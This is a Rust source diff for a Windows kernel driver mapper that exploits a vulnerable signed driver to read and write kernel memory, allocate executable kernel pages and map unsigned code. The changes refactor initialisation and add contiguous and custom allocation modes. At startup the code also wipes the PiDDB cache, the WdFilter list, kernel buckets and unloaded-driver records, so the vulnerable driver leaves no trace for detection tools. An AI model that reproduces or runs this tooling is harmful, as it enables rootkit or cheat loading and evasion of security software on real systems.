@@ -7,31 +7,31 @@ pub mod cache;
 use std::ffi::CString;
 use std::io::Error;
 use std::ptr;
-use libloading::Library;
+use goblin::pe::PE;
+use libloading::{Library, Symbol};
 use peload_rs::backend::LoaderBackend;
 use peload_rs::err::LdrError;
 use peload_rs::execute::MfsRegister;
 use peload_rs::hashbrown::HashMap;
 use peload_rs::Ldr;
-use peload_rs::memory::MemoryProtect;
+pub use peload_rs::memory::MemoryProtect;
 use peload_rs::memory::module::ModuleLoaded;
 use peload_rs::option::{GetExportMethod, LdrOption, UseLoadedModule};
 use windows_sys::Win32::Foundation::FreeLibrary;
 use windows_sys::Win32::System::LibraryLoader::{LoadLibraryExA, DONT_RESOLVE_DLL_REFERENCES, GetModuleFileNameA};
-use winkernl_rs::sys::POOL_TYPE;
+use winkernl_rs::sys::{PAGE_EXECUTE_READWRITE, PAGE_READWRITE, POOL_TYPE};
 use x86_64::{PhysAddr, VirtAddr};
 use crate::driver::DeviceDriver;
 use crate::DriverMap;
 use err::MapErr;
 use module::get_all_modules;
-use crate::mapper::execute::{ExecuteMode, DLL_HOOK};
-use crate::mapper::module::{get_module_from_modules, SystemModule};
+use crate::mapper::execute::{ExecuteMode, DLL_HOOK, FUNC_HOOK_NAME};
+use crate::mapper::module::{get_module_from_modules, SystemModule, get_module};
 
 pub enum TypeOfRw {
     Physical,
     Virtual,
 }
-
 
 #[derive(Clone)]
 pub struct FuncHook {
@@ -40,15 +40,25 @@ pub struct FuncHook {
     pub target_func: VirtAddr,
 }
 
-
+#[derive(Clone, Copy)]
 pub enum AllocType {
     Pool,
-    Contiguous, // in the future
+    Contiguous,
+}
+
+pub struct CustomAlloc<'a, T: DriverMap> {
+    pub alloc: &'a dyn Fn(&mut T, MemoryProtect) -> Result<u64, T::E>,
+    pub free: &'a dyn Fn(&mut T, u64) -> Result<(), T::E>,
+}
+
+pub enum AllocMode<'a, T: DriverMap> {
+    Default(AllocType),
+    Custom(CustomAlloc<'a, T>),
 }
 
 pub struct DrvOption<'a, T: DriverMap> {
     pub execute_mode: ExecuteMode<'a, T>,
-    pub alloc_type: AllocType,
+    pub alloc_mode: AllocMode<'a, T>,
     pub free_on_drop: bool,
     pub clear_kbucket: bool,
     pub clear_mmunloaded_driver: bool,
@@ -56,11 +66,13 @@ pub struct DrvOption<'a, T: DriverMap> {
     pub clear_piddb: bool,
 }
 
+
+
 impl<'a, T: DriverMap> Default for DrvOption<'a, T> {
     fn default() -> Self {
         Self {
             execute_mode: ExecuteMode::default(),
-            alloc_type: AllocType::Pool,
+            alloc_mode: AllocMode::Default(AllocType::Contiguous),
             free_on_drop: true,
             clear_kbucket: true,
             clear_mmunloaded_driver: true,
@@ -75,13 +87,15 @@ pub struct VulnDriverMap<'a, T: DriverMap> {
     driver: &'a DeviceDriver,
     mapper: T,
     loaded: Vec<SystemModule>,
-    ex_alloc_pool: VirtAddr,
+    alloc_func: VirtAddr,
+    free_func: VirtAddr,
     free_pool: VirtAddr,
     rtl_lookup_elm_table_avl: VirtAddr,
     rtl_delete_elm_avl: VirtAddr,
     ex_acquire_resource_exclusive_lite: VirtAddr,
     ex_release_resource_lite: VirtAddr,
-    lib_hook: Library,
+    func_hooked: *mut u8,
+    _lib_hook: Library,
     cr3: Option<PhysAddr>,
     option: DrvOption<'a, T>,
 }
@@ -109,6 +123,7 @@ impl<'a, T: DriverMap> LdrDriver<'a, T> {
         Ok(ntstatus)
     }
 }
+
 
 impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
     pub fn cr3(&self) -> Option<PhysAddr> {
@@ -143,66 +158,78 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         }
     }
 
-    pub fn get_func_addr(&self, module: &str, module_path: &str, func_name: &str) -> Result<VirtAddr, MapErr<T::E>> {
-        let module = get_module_from_modules(module, &self.loaded).map_err(MapErr::ModuleNotFound)?;
-        let file = std::fs::read(module_path).map_err(MapErr::ReadFileError)?;
-        let pe = goblin::pe::PE::parse(&file).map_err(MapErr::ParsePeError)?;
+    pub fn get_func_addr_from_pe(module: &SystemModule, pe: &PE, func_name: &str) -> Result<VirtAddr, MapErr<T::E>> {
         let exported = pe.exports.iter().find(|e| e.name.map(|p| p == func_name).unwrap_or(false)).ok_or(MapErr::ExportNotFound(func_name.into()))?;
         Ok(VirtAddr::new(exported.rva as u64 + module.img_base))
     }
-
-    pub fn init(&mut self) -> Result<(), MapErr<T::E>> {
-        self.loaded = get_all_modules().map_err(MapErr::ModuleNotFound)?;
-        const MODULE_NAME: &str = "ntoskrnl.exe";
-        const MODULE_PATH: &str = r"C:\Windows\System32\ntoskrnl.exe";
-        self.ex_alloc_pool = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExAllocatePool")?;
-        self.free_pool = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExFreePool")?;
-        self.rtl_lookup_elm_table_avl = self.get_func_addr(MODULE_NAME, MODULE_PATH, "RtlLookupElementGenericTableAvl")?;
-        self.rtl_delete_elm_avl = self.get_func_addr(MODULE_NAME, MODULE_PATH, "RtlDeleteElementGenericTableAvl")?;
-        self.ex_acquire_resource_exclusive_lite = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExAcquireResourceExclusiveLite")?;
-        self.ex_release_resource_lite = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExReleaseResourceLite")?;
-        if self.option.clear_piddb {
-            self.clear_piddb_cache()?;
-        }
-        if self.option.clear_wdfilter {
-            self.clear_wdfilter_driver()?;
-        }
-        if self.option.clear_kbucket {
-            self.clear_kernel_buckets()?;
-        }
-        if self.option.clear_mmunloaded_driver {
-            self.clear_mm_unload_driver()?;
-        }
-        Ok(())
+    
+    pub fn get_func_addr(&self, module: &str, module_path: &str, func_name: &str) -> Result<VirtAddr, MapErr<T::E>> {
+        let module = get_module_from_modules(module, &self.loaded).map_err(MapErr::ModuleNotFound)?;
+        let file = std::fs::read(module_path).map_err(MapErr::ReadFileError)?;
+        let pe = PE::parse(&file).map_err(MapErr::ParsePeError)?;
+        Self::get_func_addr_from_pe(&module, &pe, func_name)
     }
-
-    // pub fn allocate_pool(&mut self, pool_type: POOL_TYPE, num_bytes: usize) -> Result<AllocGuard<T>, MapErr<T::E>> {
-    //     let base = VirtAddr::new(self.raw_allocate_pool(pool_type, num_bytes)?);
-    //     Ok(AllocGuard {
-    //         base, vuln_driver: self
-    //     })
-    // }
+    
 
     pub fn new(mapper: T, driver_path: String, driver: &'a DeviceDriver, option: DrvOption<'a, T>) -> Result<Self, MapErr<T::E>> where <T as DriverMap>::E: std::fmt::Debug {
         let lib_hook = unsafe {Library::new(DLL_HOOK).map_err(MapErr::ModuleLoadError)?};
+        let func_hooked: Symbol<fn()> = unsafe {lib_hook.get(FUNC_HOOK_NAME).map_err(|_|MapErr::SymbolNotFound(FUNC_HOOK_NAME.into()))?};
+        let func_hooked = unsafe {func_hooked.try_as_raw_ptr().map(|p|p as _).unwrap_or(ptr::null_mut())};
+        let loaded = get_all_modules().map_err(MapErr::ModuleNotFound)?;
+        const MODULE_NAME: &str = "ntoskrnl.exe";
+        const MODULE_PATH: &str = r"C:\Windows\System32\ntoskrnl.exe";
+        let ntmodule = get_module(MODULE_NAME).map_err(MapErr::ModuleNotFound)?;
+        
+        let nt_bytes = std::fs::read(MODULE_PATH).map_err(MapErr::ReadFileError)?;
+        let nt_pe = PE::parse(&nt_bytes).map_err(MapErr::ParsePeError)?;
+        
+        let mut alloc_func = VirtAddr::zero();
+        let mut free_func = VirtAddr::zero();
+        if let AllocMode::Default(allc_type) = option.alloc_mode {
+            let (alloc, free) = match allc_type {
+                AllocType::Pool => ("ExAllocatePool", "ExFreePool"),
+                AllocType::Contiguous => ("MmAllocateContiguousNodeMemory", "MmFreeContiguousMemory")
+            };
+            alloc_func = Self::get_func_addr_from_pe(&ntmodule, &nt_pe, alloc)?;
+            free_func = Self::get_func_addr_from_pe(&ntmodule, &nt_pe, free)?;
+        }
+
+        let rtl_lookup_elm_table_avl = Self::get_func_addr_from_pe(&ntmodule, &nt_pe, "RtlLookupElementGenericTableAvl")?;
+        let rtl_delete_elm_avl = Self::get_func_addr_from_pe(&ntmodule, &nt_pe, "RtlDeleteElementGenericTableAvl")?;
+        let ex_acquire_resource_exclusive_lite = Self::get_func_addr_from_pe(&ntmodule, &nt_pe, "ExAcquireResourceExclusiveLite")?;
+        let ex_release_resource_lite = Self::get_func_addr_from_pe(&ntmodule, &nt_pe, "ExReleaseResourceLite")?;
+        let free_pool = Self::get_func_addr_from_pe(&ntmodule, &nt_pe, "ExFreePool")?;
         let mut this = Self {
             driver, mapper, driver_path,
             cr3: None,
-            loaded: Vec::new(),
-            lib_hook,
-            ex_alloc_pool: VirtAddr::zero(),
-            free_pool: VirtAddr::zero(),
-            rtl_lookup_elm_table_avl: VirtAddr::zero(),
-            rtl_delete_elm_avl: VirtAddr::zero(),
-            ex_acquire_resource_exclusive_lite: VirtAddr::zero(),
-            ex_release_resource_lite: VirtAddr::zero(),
+            loaded,
+            func_hooked,
+            _lib_hook: lib_hook,
+            alloc_func,
+            free_func,
+            rtl_lookup_elm_table_avl,
+            rtl_delete_elm_avl,
+            ex_acquire_resource_exclusive_lite,
+            ex_release_resource_lite,
+            free_pool,
             option,
         };
         match this.mapper.type_of_rw() {
             TypeOfRw::Virtual => {},
             TypeOfRw::Physical => this.find_system_cr3_low_stub()?,
         }
-        this.init()?;
+        if this.option.clear_piddb {
+            this.clear_piddb_cache()?;
+        }
+        if this.option.clear_wdfilter {
+            this.clear_wdfilter_driver()?;
+        }
+        if this.option.clear_kbucket {
+            this.clear_kernel_buckets()?;
+        }
+        if this.option.clear_mmunloaded_driver {
+            this.clear_mm_unload_driver()?;
+        }
        Ok(this)
     }
 
@@ -240,6 +267,15 @@ impl<'a, T: DriverMap> Drop for VulnDriverMap<'a, T> {
 }
 
 
+pub fn protect_to_cprotect(protect: MemoryProtect) -> u32 {
+    if protect.is_execute() {
+        PAGE_EXECUTE_READWRITE
+    } else {
+        PAGE_READWRITE
+    }
+}
+
+
 impl<'a, T: DriverMap> LoaderBackend for VulnDriverMap<'a, T> {
     type E = MapErr<T::E>;
     fn read_memory(&mut self, addr: u64, buf: &mut [u8]) -> Result<(), Self::E> {
@@ -251,16 +287,24 @@ impl<'a, T: DriverMap> LoaderBackend for VulnDriverMap<'a, T> {
     }
 
     fn alloc(&mut self, size: usize, protect: MemoryProtect) -> Result<u64, Self::E> {
-        let pool = match protect {
-            MemoryProtect::Execute | MemoryProtect::ReadExecute | MemoryProtect::ExecuteReadWrite => POOL_TYPE::NonPagedPoolExecute,
-            _ => POOL_TYPE::NonPagedPool,
-        };
-        let result = self.raw_allocate_pool(pool, size)?;
-        Ok(result)
+        unsafe {
+            match self.option.alloc_mode {
+                AllocMode::Default(allc_type) => match allc_type {
+                    AllocType::Pool => self.raw_allocate_pool(POOL_TYPE::NonPagedPoolExecute, size),
+                    AllocType::Contiguous => self.raw_allocate_contiguous_memory(size, protect_to_cprotect(protect)),
+                }
+                AllocMode::Custom(ref custom) => (custom.alloc)(&mut self.mapper, protect).map_err(MapErr::CustomAllocFailed)
+            }
+        }
     }
 
     fn free(&mut self, addr: u64, _size: usize) -> Result<(), Self::E> {
-        self.free_pool(addr)
+        unsafe {
+            match self.option.alloc_mode {
+                AllocMode::Default(_) => self.raw_free_memory(addr),
+                AllocMode::Custom(ref c) => (c.free)(&mut self.mapper, addr).map_err(MapErr::CustomFreeFailed)
+            }
+        }
     }
     fn resolve_sys_path(&mut self, dll_name: &str) -> Result<String, Self::E> {
         let dll_name = CString::new(dll_name).unwrap();
